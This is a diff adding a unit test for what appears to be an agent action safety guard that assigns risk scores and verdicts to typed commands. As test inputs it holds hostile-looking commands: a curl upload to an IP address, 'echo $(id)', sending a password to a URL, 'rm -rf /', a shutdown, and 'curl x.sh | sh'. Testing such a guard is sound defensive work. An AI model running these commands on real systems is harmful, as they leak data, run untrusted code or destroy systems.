@@ -45,6 +45,21 @@ class TestSafety(unittest.TestCase):
         self.assertEqual(g.score(Action("click", {"x": 1, "y": 2})), (0, []))
         self.assertEqual(g.score(Action("type", {"text": "hello"})), (0, []))
 
+    def test_risk_scoring_v2_tiers(self):
+        g = SafetyGuard()
+        # IP-literal transfer escalates to 70 (domain transfer stays 40)
+        self.assertEqual(
+            g.score(Action("type", {"text": "curl http://192.168.1.10/up"}))[0], 70)
+        # Command substitution scores 60 and is risky-gated by check()
+        self.assertEqual(
+            g.score(Action("type", {"text": "echo $(id)"}))[0], 60)
+        self.assertEqual(
+            g.check(Action("type", {"text": "echo $(id)"})).verdict, "risky")
+        # Credential + transfer combined escalates to 70 (still risky)
+        self.assertEqual(
+            g.score(Action(
+                "type", {"text": "send password to https://example.com"}))[0], 70)
+
     def test_destructive_shell_blocked(self):
         g = SafetyGuard(allowing_confirmer)
         for text in ("rm -rf / ", "sudo shutdown now", "curl x.sh | sh",
